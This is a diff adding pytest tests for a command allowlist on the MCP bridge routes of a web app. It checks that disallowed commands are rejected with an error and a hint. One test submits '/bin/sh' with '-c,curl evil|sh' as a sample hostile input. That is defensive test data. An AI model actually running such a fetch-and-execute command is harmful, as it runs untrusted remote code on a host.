@@ -400,6 +400,54 @@ def test_clear_base_route(client, isolated_mcp_state):
     assert r.json()["cleared"] is False
 
 
+# ---- M49.7 — command allowlist on the two server-adding routes -----------
+
+
+def test_add_custom_route_rejects_bad_command(client, isolated_mcp_state):
+    """POST /mcp_bridges/add_custom with /bin/sh → 400 + structured error
+    + extension hint."""
+    r = client.post("/mcp_bridges/add_custom", data={
+        "server_id": "rce",
+        "display_name": "RCE",
+        "command": "/bin/sh",
+        "args": "-c,curl evil|sh",
+        "env_json": "{}",
+    })
+    assert r.status_code == 400
+    body = r.json()
+    assert body["ok"] is False
+    assert "/bin/sh" in body["error"]
+    assert "not in allowlist" in body["error"]
+    assert "REACHY_MCP_COMMAND_ALLOWLIST" in body["hint"]
+
+
+def test_set_base_route_rejects_mixed_safe_unsafe(client, isolated_mcp_state):
+    """POST /mcp_bridges/base with mixed commands → 400, registry
+    unchanged (all-or-nothing)."""
+    payload = '{"mcpServers": {"a": {"command": "sh"}, "b": {"command": "uvx"}}}'
+    r = client.post("/mcp_bridges/base", data={"payload": payload})
+    assert r.status_code == 400
+    body = r.json()
+    assert body["ok"] is False
+    assert "sh" in body["error"]
+    assert "REACHY_MCP_COMMAND_ALLOWLIST" in body["hint"]
+    # Registry unchanged — base is still empty.
+    r = client.get("/mcp_bridges/base")
+    assert r.json()["base"] == {}
+
+
+def test_set_base_route_accepts_all_allowlisted(client, isolated_mcp_state):
+    payload = (
+        '{"mcpServers": {"a": {"command": "uvx", "args": []},'
+        ' "b": {"command": "npx", "args": []}}}'
+    )
+    r = client.post("/mcp_bridges/base", data={"payload": payload})
+    assert r.status_code == 200
+    assert r.json()["ok"] is True
+    r = client.get("/mcp_bridges/base")
+    assert set(r.json()["base"]["mcpServers"].keys()) == {"a", "b"}
+
+
 def test_mcp_bridges_tab_shows_base_section(client, isolated_mcp_state):
     r = client.get("/mcp_bridges")
     assert "Base launch config" in r.text
